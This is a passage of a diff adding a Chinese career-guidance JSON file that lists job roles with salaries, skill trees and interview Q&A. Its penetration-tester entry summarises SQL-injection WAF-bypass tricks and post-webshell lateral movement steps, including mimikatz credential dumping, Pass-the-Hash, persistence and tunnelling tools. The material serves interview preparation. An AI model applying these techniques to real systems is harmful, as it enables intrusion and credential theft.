+        "difficulty": "medium",
+        "q": "亚稳态是什么？如何解决跨时钟域问题？",
+        "a": "亚稳态：触发器不满足setup/hold时间，输出不确定态。CDC方案：1.两级同步器(单bit)；2.异步FIFO(多bit+格雷码)；3.DMUX(数据+使能信号同步)。",
+        "link": ""
+      },
+      {
+        "category": "时序",
+        "difficulty": "hard",
+        "q": "建立时间(Setup)和保持时间(Hold)的概念？",
+        "a": "Setup：时钟有效沿前数据需稳定的最小时间→路径太慢→减逻辑/提电压/降频；Hold：时钟有效沿后数据需稳定的最小时间→路径太快→加Buffer/Delay。Hold优先级更高(芯片会坏)。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "RTL设计",
+        "type": "core",
+        "children": [
+          {
+            "name": "Verilog/SystemVerilog",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "数字电路设计",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "综合与时序收敛",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "EDA工具",
+        "type": "core",
+        "children": [
+          {
+            "name": "Synopsys VCS/DC",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Cadence Genus/Innovus",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "验证",
+        "type": "recommended",
+        "children": [
+          {
+            "name": "UVM验证方法学",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "FPGA原型验证",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "quantum",
+    "icon": "⚛️",
+    "title": "量子计算研究员",
+    "desc": "研究量子算法与量子计算机体系结构",
+    "salary": "40k-100k",
+    "demand": "极高",
+    "skills": [
+      {
+        "name": "量子力学",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "量子算法",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Qiskit/Cirq编程",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "量子纠错",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Python/数学",
+        "importance": 4,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "数学与物理基础",
+      "量子计算理论",
+      "量子编程",
+      "量子纠错",
+      "前沿方向"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "本源量子/阿里达摩院",
+        "position": "量子算法研究员",
+        "salary": "50k-100k·16薪",
+        "tags": [
+          "博士",
+          "量子算法",
+          "顶会论文",
+          "NISQ"
+        ],
+        "desc": "负责量子算法设计与NISQ时代应用探索"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "IBM Quantum",
+        "position": "Quantum Research Scientist",
+        "salary": "80k-120k·年薪",
+        "tags": [
+          "PhD",
+          "量子纠错",
+          "超导量子比特",
+          "论文"
+        ],
+        "desc": "负责超导量子计算机纠错码与系统优化"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "算法",
+        "difficulty": "hard",
+        "q": "Shor算法为什么能威胁RSA加密？",
+        "a": "Shor算法通过量子傅里叶变换(QFT)高效解决大数质因数分解问题，复杂度O((log N)^3)。RSA安全性基于经典计算机分解大数的困难性。Shor算法将指数级加速→RSA需升级到量子安全(PQC)。",
+        "link": "https://arxiv.org/abs/quant-ph/9508027"
+      },
+      {
+        "category": "NISQ",
+        "difficulty": "medium",
+        "q": "VQE(Variational Quantum Eigensolver)的应用场景？",
+        "a": "VQE是NISQ时代最实用的量子-经典混合算法。量子电路制备试探态→测量期望值→经典优化器更新参数→迭代。主要应用：量子化学(分子基态能量)、材料科学、优化问题。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "理论基础",
+        "type": "core",
+        "children": [
+          {
+            "name": "量子力学",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "线性代数/群论",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      },
+      {
+        "name": "量子算法",
+        "type": "core",
+        "children": [
+          {
+            "name": "Shor/Grover算法",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "VQE/QAOA(NISQ)",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "量子编程",
+        "type": "core",
+        "children": [
+          {
+            "name": "Qiskit/Cirq",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "量子纠错码",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "networkeng",
+    "icon": "🌐",
+    "title": "网络工程师",
+    "desc": "设计企业网络架构，保障网络稳定与安全",
+    "salary": "15k-35k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "TCP/IP协议栈",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "路由交换(CCNP/CCIE)",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "网络安全(防火墙/VPN)",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "SDN/NFV",
+        "importance": 3,
+        "courseId": null
+      },
+      {
+        "name": "Python自动化",
+        "importance": 3,
+        "courseId": "clang"
+      }
+    ],
+    "learningPath": [
+      "网络基础",
+      "路由交换",
+      "网络安全",
+      "自动化运维",
+      "SDN/云网络"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "华为",
+        "position": "数通网络工程师",
+        "salary": "18k-35k·16薪",
+        "tags": [
+          "HCIE/CCIE",
+          "BGP/OSPF",
+          "MPLS",
+          "数据中心网络"
+        ],
+        "desc": "负责企业核心网络设计与运维"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "阿里云",
+        "position": "云网络工程师",
+        "salary": "20k-40k·16薪",
+        "tags": [
+          "VPC",
+          "SDN",
+          "大规模网络",
+          "Python"
+        ],
+        "desc": "负责阿里云全球网络架构规划"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "协议",
+        "difficulty": "medium",
+        "q": "OSPF和BGP协议分别用什么场景？",
+        "a": "OSPF：内部网关协议(IGP)，链路状态算法、收敛快、适合企业园区和数据中心内部；BGP：外部网关协议(EGP)，路径向量算法、策略丰富、适合运营商之间和跨域路由。",
+        "link": ""
+      },
+      {
+        "category": "安全",
+        "difficulty": "medium",
+        "q": "IPSEC VPN的工作原理？",
+        "a": "两阶段协商：IKE Phase1(ISAKMP)→建立安全通道、认证对端；IKE Phase2(IPSec SA)→协商实际加密参数。数据面用ESP(AH)协议加密/认证IP报文。支持隧道模式和传输模式。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "路由交换",
+        "type": "core",
+        "children": [
+          {
+            "name": "TCP/IP深入",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "OSPF/BGP",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "VLAN/STP",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      },
+      {
+        "name": "网络安全",
+        "type": "core",
+        "children": [
+          {
+            "name": "防火墙/VPN",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "ACL/策略路由",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "自动化",
+        "type": "recommended",
+        "children": [
+          {
+            "name": "Python网络自动化",
+            "type": "recommended",
+            "proficiency": "入门"
+          },
+          {
+            "name": "SDN/NFV",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "pentest",
+    "icon": "🔐",
+    "title": "渗透测试工程师",
+    "desc": "安全漏洞挖掘与渗透测试，发现系统安全风险",
+    "salary": "20k-50k",
+    "demand": "高",
+    "skills": [
+      {
+        "name": "Web安全(OWASP)",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "渗透测试工具",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "代码审计",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Python/Bash脚本",
+        "importance": 4,
+        "courseId": "clang"
+      },
+      {
+        "name": "内网渗透",
+        "importance": 4,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "安全基础",
+      "渗透工具",
+      "代码审计",
+      "内网渗透",
+      "红队/APT"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "奇安信/深信服",
+        "position": "高级渗透测试工程师",
+        "salary": "25k-50k·15薪",
+        "tags": [
+          "渗透测试",
+          "代码审计",
+          "APT经验",
+          "CISP/OSCP"
+        ],
+        "desc": "负责政企客户安全评估与红队演练"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "字节跳动",
+        "position": "安全工程师(攻防)",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "Web安全",
+          "内网渗透",
+          "应急响应",
+          "SRC排名"
+        ],
+        "desc": "负责字节系产品安全测试与漏洞挖掘"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "漏洞",
+        "difficulty": "medium",
+        "q": "SQL注入有哪些绕过WAF的方法？",
+        "a": "1.大小写混合(UnIoN SeLeCt)；2.双写绕过(uniunionon)；3.注释符替代(-- -→#)；4.编码绕过(URL/Unicode/Hex)；5.等价函数替换(load_file→hex+substr)；6.HTTP参数污染。关键是变形绕过正则匹配。",
+        "link": ""
+      },
+      {
+        "category": "内网",
+        "difficulty": "hard",
+        "q": "拿到一个WebShell后如何进行内网横向移动？",
+        "a": "1.信息收集(ipconfig/route/arp/netstat/域信息)；2.凭据获取(mimikatz/抓hash/明文密码)；3.横向工具(PsExec/WMI/SMB/Pass-the-Hash)；4.权限维持(计划任务/服务/注册表)；5.隧道代理(FRP/EW/reGeorg)。核心：低调、找域控、维持持久化。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "Web安全",
+        "type": "core",
+        "children": [
+          {
+            "name": "OWASP Top 10",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "渗透测试工具",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "代码审计",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "内网渗透",
+        "type": "core",
+        "children": [
+          {
+            "name": "域渗透",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "横向移动",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "C2框架",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "红队",
+        "type": "recommended",
+        "children": [
+          {
+            "name": "免杀技术",
+            "type": "recommended",
+            "proficiency": "入门"
+          },
+          {
+            "name": "APT攻击模拟",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "datacompliance",
+    "icon": "📋",
+    "title": "数据合规专家",
+    "desc": "负责GDPR/数据安全法等数据合规工作",
+    "salary": "20k-45k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "GDPR/个人信息保护法",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "数据分类分级",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "隐私影响评估(PIA)",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "技术理解力",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "审计与合规流程",
+        "importance": 4,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "法规基础",
+      "隐私工程",
+      "技术理解",
+      "合规体系"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "数据合规专家",
+        "salary": "30k-55k·15薪",
+        "tags": [
+          "GDPR",
+          "个保法",
+          "隐私工程",
+          "CIPP/E"
+        ],
+        "desc": "负责TikTok全球数据合规体系搭建"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "蚂蚁集团",
+        "position": "隐私合规工程师",
+        "salary": "25k-50k·16薪",
+        "tags": [
+          "隐私计算",
+          "数据安全",
+          "合规审计",
+          "法律+技术"
+        ],
+        "desc": "负责蚂蚁隐私保护与数据安全合规"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "法规",
+        "difficulty": "medium",
+        "q": "GDPR和个保法的主要差异？",
+        "a": "GDPR：适用范围广(处理欧盟公民数据即适用)；有域外效力；罚款上限为全球年营业额4%。个保法：适用于中国境内处理个人信息；强调单独同意/撤回同意；个人信息出境需安全评估。两者共同点：最小必要、目的限制、数据主体权利(查阅/更正/删除)。",
+        "link": ""
+      },
+      {
+        "category": "隐私",
+        "difficulty": "medium",
+        "q": "什么是差分隐私(Differential Privacy)？",
+        "a": "差分隐私通过添加随机噪声保护个体隐私，使得攻击者无法判断某个个体是否在数据集中。ε(隐私预算)越小隐私保护越强但数据可用性越低。苹果/Google在设备端使用本地差分隐私收集统计信息。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "法规知识",
+        "type": "core",
+        "children": [
+          {
+            "name": "GDPR/个保法",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "数据安全法",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      },
+      {
+        "name": "隐私工程",
+        "type": "core",
+        "children": [
+          {
+            "name": "Privacy by Design",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "PIA/DPIA",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "技术能力",
+        "type": "recommended",
+        "children": [
+          {
+            "name": "隐私计算",
+            "type": "recommended",
+            "proficiency": "入门"
+          },
+          {
+            "name": "数据加密/脱敏",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "k8sengineer",
+    "icon": "🛡️",
+    "title": "容器化/K8s工程师",
+    "desc": "Kubernetes集群管理与容器化平台运维",
+    "salary": "25k-50k",
+    "demand": "高",
+    "skills": [
+      {
+        "name": "Kubernetes",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Docker/容器技术",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Helm/Kustomize",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Prometheus/Grafana",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Go/Python运维开发",
+        "importance": 3,
+        "courseId": "clang"
+      }
+    ],
+    "learningPath": [
+      "容器基础",
+      "Kubernetes核心",
+      "K8s进阶",
+      "可观测性",
+      "Service Mesh与GitOps"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "K8s平台工程师",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "K8s",
+          "大规模集群",
+          "Operator开发",
+          "Go"
+        ],
+        "desc": "负责字节跳动全球K8s集群管理与平台开发"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "阿里云",
+        "position": "容器服务工程师",
+        "salary": "25k-50k·16薪",
+        "tags": [
+          "ACK",
+          "Serverless K8s",
+          "Docker",
+          "多集群管理"
+        ],
+        "desc": "负责阿里云容器服务ACK产品研发与运维"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "K8s",
+        "difficulty": "hard",
+        "q": "Kubernetes中Deployment和StatefulSet的区别？",
+        "a": "Deployment：无状态应用、Pod可互换、随机命名；StatefulSet：有状态应用、Pod有固定标识(name-0/1/2)、有序扩缩容(0→N, N→0)、持久化存储(PVC模板+VolumeClaimTemplate)。适合数据库/消息队列等有状态服务。",
+        "link": "https://kubernetes.io/docs/concepts/workloads/controllers/statefulset/"
+      },
+      {
+        "category": "容器",
+        "difficulty": "medium",
+        "q": "Docker镜像分层原理？如何减小镜像体积？",
+        "a": "每层对应Dockerfile的一条指令，层之间共享(写时复制)。减小体积：1.多阶段构建(编译和运行分离)；2.选alpine等轻量基础镜像；3.合并RUN指令减少层数；4..dockerignore排除无关文件。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "容器化",
+        "type": "core",
+        "children": [
+          {
+            "name": "Docker",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "容器安全",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "Kubernetes",
+        "type": "core",
+        "children": [
+          {
+            "name": "核心对象",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "Helm/Operator",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Service Mesh",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "DevOps",
+        "type": "core",
+        "children": [
+          {
+            "name": "GitOps(ArgoCD)",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "可观测性",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "cicdengineer",
+    "icon": "🔄",
+    "title": "CI/CD工程师",
+    "desc": "构建持续集成与持续交付流水线",
+    "salary": "20k-40k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "Jenkins/GitLab CI",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Git/GitHub/GitLab",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Docker/K8s",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Shell/Python脚本",
+        "importance": 4,
+        "courseId": "clang"
+      },
+      {
+        "name": "ArgoCD/GitOps",
+        "importance": 3,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "版本控制",
+      "CI/CD基础",
+      "容器化构建",
+      "持续部署",
+      "DevOps平台"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "DevOps工程师",
+        "salary": "25k-50k·15薪",
+        "tags": [
+          "CI/CD",
+          "GitOps",
+          "K8s",
+          "Go/Python"
+        ],
+        "desc": "负责字节跳动全球CI/CD平台建设与优化"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "某金融科技",
+        "position": "DevOps平台工程师",
+        "salary": "20k-40k·14薪",
+        "tags": [
+          "Jenkins",
+          "GitLab CI",
+          "合规要求",
+          "自动化测试集成"
+        ],
+        "desc": "负责金融级CI/CD流水线搭建与维护"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "CI/CD",
+        "difficulty": "medium",
+        "q": "Jenkins Pipeline和GitLab CI有什么区别？",
+        "a": "Jenkins：插件生态丰富、灵活度高、Master/Agent架构、Groovy DSL定义Pipeline；GitLab CI：与GitLab深度集成、YAML定义、Runner自动注册、内置容器仓库。GitLab CI更现代化，Jenkins更成熟灵活。",
+        "link": ""
+      },
+      {
+        "category": "部署",
+        "difficulty": "medium",
+        "q": "蓝绿部署和金丝雀部署的区别和应用场景？",
+        "a": "蓝绿：维护两套完全环境(蓝/绿)、切换流量实现零停机、回滚快但资源翻倍；金丝雀：逐步将少量流量切到新版本→监控→扩大比例→全量切换。蓝绿适合快速回滚关键服务，金丝雀适合逐步验证新版本质量。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "版本控制",
+        "type": "core",
+        "children": [
+          {
+            "name": "Git高级操作",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "分支策略(GitFlow/Trunk)",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "CI/CD工具",
+        "type": "core",
+        "children": [
+          {
+            "name": "Jenkins/GitLab CI",
+            "type": "core",
+            " proficiency": "精通"
+          },
+          {
+            "name": "Docker构建",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "持续部署",
+        "type": "core",
+        "children": [
+          {
+            "name": "GitOps(ArgoCD)",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "蓝绿/金丝雀部署",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "perfengineer",
+    "icon": "⚡",
+    "title": "性能优化工程师",
+    "desc": "系统性能调优，提升服务响应速度与吞吐量",
+    "salary": "25k-55k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "性能分析方法论",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Java/Go/C++",
+        "importance": 4,
+        "courseId": "clang"
+      },
+      {
+        "name": "JVM调优",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Linux性能工具",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "数据库调优",
+        "importance": 4,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "操作系统基础",
+      "性能分析方法",
+      "JVM/GC调优",
+      "数据库调优",
+      "全链路压测"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "阿里巴巴",
+        "position": "性能优化专家",
+        "salary": "35k-65k·16薪",
+        "tags": [
+          "JVM调优",
+          "全链路压测",
+          "高并发优化",
+          "5年以上"
+        ],
+        "desc": "负责双11/618大促核心链路性能优化"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "字节跳动",
+        "position": "性能优化工程师",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "Go/Java",
+          "系统调优",
+          "性能分析",
+          "容量规划"
+        ],
+        "desc": "负责抖音核心服务性能瓶颈分析与优化"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "JVM",
+        "difficulty": "hard",
+        "q": "Full GC频繁发生怎么排查和优化？",
+        "a": "1.分析GC日志(GCViewer/GCEasy)→确认GC频率和耗时；2.jmap dump堆内存→MAT分析大对象/泄漏；3.检查是否创建了过多大对象→调大年轻代；4.检查元空间(Metaspace)是否不足；5.检查是否有System.gc()显式调用(-XX:+DisableExplicitGC)。",
+        "link": ""
+      },
+      {
+        "category": "系统",
+        "difficulty": "medium",
+        "q": "如何分析一个服务的P99延迟突然升高？",
+        "a": "1.确认影响范围(单机/集群/区域)；2.用USE方法检查资源(CPU/内存/IO/网络)；3.火焰图分析CPU热点；4.分布式追踪(Jaeger/SkyWalking)找最慢的span；5.检查依赖服务(数据库/缓存/RPC)的延迟变化；6.查GC停顿和锁竞争。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "分析方法",
+        "type": "core",
+        "children": [
+          {
+            "name": "USE/RED方法论",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "火焰图/追踪",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "容量规划",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "系统调优",
+        "type": "core",
+        "children": [
+          {
+            "name": "Linux性能工具",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "JVM/GC调优",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "网络调优",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "存储调优",
+        "type": "recommended",
+        "children": [
+          {
+            "name": "MySQL/Redis调优",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "缓存策略",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "autotest",
+    "icon": "🧪",
+    "title": "自动化测试工程师",
+    "desc": "使用Selenium/Appium构建自动化测试框架",
+    "salary": "15k-30k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "Selenium/Appium",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Python/Java",
+        "importance": 4,
+        "courseId": "clang"
+      },
+      {
+        "name": "测试框架(Pytest/TestNG)",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "CI/CD集成",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "性能测试(JMeter)",
+        "importance": 3,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "测试基础",
+      "自动化框架",
+      "测试开发",
+      "CI/CD集成",
+      "专项测试"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "测试开发工程师",
+        "salary": "20k-40k·15薪",
+        "tags": [
+          "自动化框架",
+          "Python",
+          "CI/CD",
+          "性能测试"
+        ],
+        "desc": "负责抖音/TikTok质量保障自动化体系建设"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "腾讯",
+        "position": "自动化测试工程师",
+        "salary": "15k-30k·16薪",
+        "tags": [
+          "Selenium",
+          "Appium",
+          "接口测试",
+          "测试平台"
+        ],
+        "desc": "负责微信生态产品自动化测试"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "框架",
+        "difficulty": "medium",
+        "q": "Page Object模式是什么？有什么优势？",
+        "a": "Page Object将每个页面封装为对象，页面的元素定位和操作封装在对象方法中。优势：1.代码复用(多测试共享页面对象)；2.维护方便(页面变化只需改一处)；3.可读性好(测试代码描述业务流程)。",
+        "link": "https://www.selenium.dev/documentation/test_practices/encouraged/page_object_models/"
+      },
+      {
+        "category": "实践",
+        "difficulty": "easy",
+        "q": "如何提高自动化测试的稳定性？",
+        "a": "1.智能等待(显式等待替代sleep)；2.测试用例独立性(不依赖执行顺序)；3.失败重试机制(Pytest-rerunfailures)；4.测试数据隔离(每个case独立数据)；5.环境稳定(Docker化测试环境)；6.合理的断言粒度。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "自动化框架",
+        "type": "core",
+        "children": [
+          {
+            "name": "Selenium/Appium",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "Page Object模式",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      },
+      {
+        "name": "测试开发",
+        "type": "core",
+        "children": [
+          {
+            "name": "Python/Pytest",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Allure报告",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "专项测试",
+        "type": "recommended",
+        "children": [
+          {
+            "name": "接口测试",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "JMeter性能测试",
+            "type": "optional",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "perftest",
+    "icon": "📈",
+    "title": "性能测试工程师",
+    "desc": "使用JMeter进行高并发压力测试与性能分析",
+    "salary": "18k-35k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "JMeter/LoadRunner",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "性能分析",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Linux/系统监控",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Python/Shell脚本",
+        "importance": 3,
+        "courseId": "clang"
+      },
+      {
+        "name": "数据库监控",
+        "importance": 4,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "性能测试基础",
+      "JMeter深入",
+      "系统监控",
+      "数据库监控",
+      "全链路压测"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "阿里巴巴",
+        "position": "性能测试工程师",
+        "salary": "20k-40k·16薪",
+        "tags": [
+          "JMeter",
+          "全链路压测",
+          "系统分析",
+          "高并发"
+        ],
+        "desc": "负责双11/618全链路性能压测与容量评估"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "美团",
+        "position": "性能测试专家",
+        "salary": "25k-45k·15薪",
+        "tags": [
+          "压力测试",
+          "性能监控",
+          "瓶颈定位",
+          "自动化压测平台"
+        ],
+        "desc": "负责外卖/打车核心链路性能保障"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "JMeter",
+        "difficulty": "medium",
+        "q": "JMeter分布式压测如何配置？",
+        "a": "1.配置Master(控制机)和Slave(执行机)的rmi端口和IP；2.Slave启动jmeter-server；3.Master在jmeter.properties中配置remote_hosts=slave_ip；4.分布式执行时Master聚合Slave结果。注意：时序同步问题、网络带宽限制。",
+        "link": "https://jmeter.apache.org/usermanual/remote-test.html"
+      },
+      {
+        "category": "分析",
+        "difficulty": "medium",
+        "q": "TPS上不去怎么分析瓶颈？",
+        "a": "自底向上分析：1.压测机→CPU/内存/网络带宽是否满；2.网络→带宽/延迟/丢包；3.应用服务器→CPU使用率/GC情况/线程池/连接池；4.数据库→慢查询/锁等待/连接数/IO；5.缓存→命中率/连接数。逐层排除找到瓶颈层。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "性能测试工具",
+        "type": "core",
+        "children": [
+          {
+            "name": "JMeter",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "分布式压测",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "系统监控",
+        "type": "core",
+        "children": [
+          {
+            "name": "Linux性能监控",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Prometheus/Grafana",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "数据库监控",
+        "type": "core",
+        "children": [
+          {
+            "name": "MySQL慢查询分析",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Redis监控",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ]
+  }
+]
